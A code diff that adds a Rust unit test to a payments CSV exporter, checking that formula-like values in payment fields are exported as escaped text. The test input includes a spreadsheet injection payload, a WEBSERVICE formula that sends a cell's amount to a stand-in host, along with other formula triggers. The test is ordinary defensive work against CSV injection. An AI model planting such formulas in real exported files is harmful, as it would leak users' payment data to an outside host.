@@ -560,6 +560,22 @@ mod tests {
 	}
 
 	#[test]
+	fn a_payment_id_that_is_a_formula_is_exported_as_text() {
+		let formula = r#"=WEBSERVICE("https://x.invalid/?amount="&E2)"#;
+		let csv = payments_csv(&[PaymentRow {
+			id: formula.into(),
+			hash: "@SUM(1)".into(),
+			type_label: "+1+1".into(),
+			amount_msat: Some(5_000),
+			fee_paid_msat: None,
+			direction: 1,
+			status: 1,
+			timestamp: 1_700_000_000,
+		}]);
+		assert_eq!(csv.lines().nth(1).unwrap(), r#""'=WEBSERVICE(""https://x.invalid/?amount=""&E2)",'+1+1,Outbound,Succeeded,5000,,1700000000,2023-11-14T22:13:20+00:00,'@SUM(1)"#);
+	}
+
+	#[test]
 	fn settlement_overrides_label() {
 		assert_eq!(payment_type_label_str("Spontaneous", Some(SettlementKind::Stability)), "Stability");
 		assert_eq!(payment_type_label_str("Spontaneous", Some(SettlementKind::Trade)), "Trade");
